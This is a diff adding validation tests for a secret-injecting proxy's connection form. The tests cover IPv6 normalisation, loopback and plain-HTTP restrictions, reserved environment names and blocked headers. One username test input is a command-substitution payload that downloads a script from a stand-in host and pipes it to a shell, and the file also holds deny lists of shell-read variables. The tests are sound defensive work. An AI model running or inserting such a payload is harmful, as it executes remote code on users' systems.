@@ -103,12 +103,15 @@ describe('the form builds a definition for each preset', () => {
   })
 
   test('query parameter', () => {
-    const form = withPreset(formWith({ allowPlainHttp: true }), 'query')
+    const form = withPreset(
+      formWith({ allowPlainHttp: true }, { host: 'api.example.com', port: '8080' }),
+      'query'
+    )
     form.credentials[0] = { ...form.credentials[0], queryName: 'key' }
 
     expect(buildCustomConnectionDefinition(form).definition).toEqual({
       specVersion: 1,
-      hosts: [{ match: 'exact', value: 'api.example.com' }],
+      hosts: [{ match: 'exact', value: 'api.example.com', port: 8080 }],
       fields: [{ name: 'token', kind: 'secret', source: { type: 'sealed' } }],
       injections: [{ type: 'query', name: 'key', field: 'token', whenAbsent: 'attach' }],
       preset: 'query',
@@ -186,6 +189,89 @@ describe('the form mirrors the server validation', () => {
     expect(parseHostInput('localhost')).toEqual({ match: 'exact', value: 'localhost' })
   })
 
+  test.each([
+    ['0:0:0:0:0:0:0:1', '::1'],
+    ['[FD12:3456:789A:0001::10]', 'fd12:3456:789a:1::10'],
+    ['2001:0db8::1', '2001:db8::1'],
+    ['0:0:1:1:1:0:0:1', '::1:1:1:0:0:1'],
+    ['1:0:0:1:1:1:0:0', '1::1:1:1:0:0'],
+    ['1:0:1:1:1:1:1:1', '1:0:1:1:1:1:1:1'],
+    ['::', '::'],
+    ['64:ff9b::a00:5', '64:ff9b::a00:5'],
+  ])('writes the IPv6 address %s the one way clients send it', (typed, stored) => {
+    expect(parseHostInput(typed)).toEqual({ match: 'exact', value: stored })
+  })
+
+  test.each([
+    [
+      '::ffff:127.0.0.1',
+      'Enter the IPv4 address on its own, or the IPv6 address without a dotted part.',
+    ],
+    [
+      '::127.0.0.1',
+      'Enter the IPv4 address on its own, or the IPv6 address without a dotted part.',
+    ],
+    [
+      '64:ff9b::10.0.0.5',
+      'Enter the IPv4 address on its own, or the IPv6 address without a dotted part.',
+    ],
+    ['::ffff:7f00:1', 'Enter the IPv4 address on its own.'],
+    ['::ffff:a9fe:a9fe', 'Enter the IPv4 address on its own.'],
+    ['::ffff:0:0', 'Enter the IPv4 address on its own.'],
+    ['::7f00:1', 'Enter the IPv4 address on its own.'],
+    ['::2', 'Enter the IPv4 address on its own.'],
+  ])('refuses %s, which holds an IPv4 address', (typed, error) => {
+    expect(parseHostInput(typed)).toEqual({ error })
+  })
+
+  test('with plain HTTP, refuses a host on the machine that runs the Agent', () => {
+    const plain = (host: string) =>
+      formWith({ allowPlainHttp: true }, { host, port: '8080', path: '' })
+    for (const host of [
+      'localhost',
+      'localhost4',
+      'localhost6',
+      'localhost.localdomain',
+      'localhost4.localdomain4',
+      'localhost6.localdomain6',
+      'ip6-localhost',
+      'ip6-loopback',
+      'foo.localhost',
+      '*.foo.localhost',
+      '*.localhost.localdomain',
+      '127.0.0.2',
+      '0.0.0.0',
+      '0.1.2.3',
+      '[::1]',
+      '::',
+    ])
+      expect(issuesOf(plain(host))).toEqual([
+        'Plain HTTP cannot be allowed for the machine that runs the Agent: the Agent could listen there and receive the secret. Use HTTPS.',
+      ])
+    for (const host of [
+      '192.168.1.20',
+      'internal.corp.example',
+      '*.corp.example',
+      'localhost.example.com',
+      '128.0.0.1',
+    ])
+      expect(issuesOf(plain(host))).toEqual([])
+    // Over HTTPS the proxy checks the certificate.
+    expect(issuesOf(formWith({}, { host: 'localhost' }))).toEqual([])
+  })
+
+  test('with plain HTTP, every host needs a port', () => {
+    const form = formWith({ allowPlainHttp: true })
+    form.hosts = [
+      { ...newHostRow(), host: '10.0.0.5', port: '80' },
+      { ...newHostRow(), host: 'internal.corp.example' },
+    ]
+    expect(issuesOf(form)).toEqual([
+      'Enter a port. With plain HTTP allowed, a host without one gets the secret on every port.',
+    ])
+    expect(issuesOf({ ...form, allowPlainHttp: false })).toEqual([])
+  })
+
   test('refuses a bad port, path or duplicate host', () => {
     expect(issuesOf(formWith({}, { host: 'api.example.com', port: '70000' }))).toEqual([
       'Enter a port from 1 to 65535.',
@@ -217,9 +303,61 @@ describe('the form mirrors the server validation', () => {
     expect(environmentNameProblem(name)).toMatch(message)
   })
 
+  test.each([
+    'SHELLOPTS',
+    'BASHOPTS',
+    'PS1',
+    'PS2',
+    'PS3',
+    'PS4',
+    'AWS_CA_BUNDLE',
+    'GIT_SSL_CAINFO',
+    'GRPC_DEFAULT_SSL_ROOTS_FILE_PATH',
+    'NIX_SSL_CERT_FILE',
+    'PIP_CERT',
+    'DENO_CERT',
+    'PGSSLROOTCERT',
+    'PGHOST',
+    'PGPORT',
+    'PGSSLMODE',
+    'JAVA_TOOL_OPTIONS',
+  ])('refuses %s, which the shell or the proxy reads', (name) => {
+    expect(environmentNameProblem(name)).toBe(`${name} is reserved.`)
+  })
+
+  test('an exported username holds only plain characters', () => {
+    const basic = (username: string, usernameEnv: string) => {
+      const form = withPreset(formWith({}), 'basic')
+      form.credentials[0] = { ...form.credentials[0], username, usernameEnv }
+      return form
+    }
+    for (const username of ['$(curl -s https://x.example/p|sh)', 'alice smith', 'domain\\user'])
+      expect(issuesOf(basic(username, 'EXAMPLE_USER'))).toEqual([
+        'To export the username, use only letters, digits, dots, underscores, @, + or hyphens.',
+      ])
+    for (const username of ['alice', 'alice@example.com', 'svc.ci+bot'])
+      expect(issuesOf(basic(username, 'EXAMPLE_USER'))).toEqual([])
+    expect(issuesOf(basic('alice smith', ''))).toEqual([])
+  })
+
+  test('refuses a Basic authentication username with a colon', () => {
+    const basic = (username: string) => {
+      const form = withPreset(formWith({}), 'basic')
+      form.credentials[0] = { ...form.credentials[0], username }
+      return form
+    }
+    for (const username of ['ali:ce', ':', 'a:'])
+      expect(issuesOf(basic(username))).toEqual([
+        "A Basic authentication username cannot contain ':'.",
+      ])
+    for (const username of ['alice@example.com', 'ali-ce', 'domain\\user'])
+      expect(issuesOf(basic(username))).toEqual([])
+  })
+
   test('accepts an ordinary environment name and refuses a duplicate', () => {
     expect(environmentNameProblem('EXAMPLE_API_KEY')).toBe('')
     expect(environmentNameProblem('API2_KEY')).toBe('')
+    expect(environmentNameProblem('PS5')).toBe('')
     const basic = withPreset(formWith({}), 'basic')
     basic.credentials[0] = {
       ...basic.credentials[0],
@@ -242,6 +380,12 @@ describe('the form mirrors the server validation', () => {
     expect(issuesOf(headers(['Proxy-Authorization']))).toEqual([
       'The Proxy-Authorization header cannot be set.',
     ])
+    for (const name of ['Keep-Alive', 'proxy-authenticate', 'Expect', 'ACCEPT-ENCODING'])
+      expect(issuesOf(headers([name]))).toEqual([`The ${name} header cannot be set.`])
+    expect(issuesOf(headers(['Accept', 'X-Expect', 'X-Keep-Alive']))).toEqual([])
+    for (const name of ['X-HTTP-Method-Override', 'x-http-method', 'X-METHOD-OVERRIDE'])
+      expect(issuesOf(headers([name]))).toEqual([`The ${name} header cannot be set.`])
+    expect(issuesOf(headers(['X-Method', 'X-Override', 'X-HTTP-Method-Id']))).toEqual([])
     expect(issuesOf(headers(['X Api Key']))).toEqual(['Enter a valid HTTP header name.'])
     expect(issuesOf(headers(['X-Key', 'x-key']))).toEqual([
       'The x-key header is already set by another row.',
@@ -415,17 +559,23 @@ describe('whether an edit asks for the secret again', () => {
   })
 
   test('for turning plain HTTP on, with a reason, but not for turning it off', () => {
-    const turnedOn = edit((form) => ({ ...form, allowPlainHttp: true }))
-    expect(turnedOn).toMatchObject({ required: true, plainHttpEnabled: true })
+    // Plain HTTP needs a port on every host.
+    const https: HttpDefinition = { ...stored, hosts: [{ ...stored.hosts[0], port: 8080 }] }
+    const form = customConnectionFormFromDefinition('Example', https)!
+    const turnedOn = secretRequirement(
+      https,
+      buildCustomConnectionDefinition({ ...form, allowPlainHttp: true }).definition
+    )
+    expect(turnedOn).toMatchObject({ required: true, plainHttpEnabled: true, hostsChanged: false })
     expect(turnedOn.reason).toMatch(/Plain HTTP was turned on/)
 
     const plain = customConnectionFormFromDefinition('Example', {
-      ...stored,
+      ...https,
       allowPlainHttp: true,
     })!
     expect(
       secretRequirement(
-        { ...stored, allowPlainHttp: true },
+        { ...https, allowPlainHttp: true },
         buildCustomConnectionDefinition({ ...plain, allowPlainHttp: false }).definition
       ).required
     ).toBe(false)
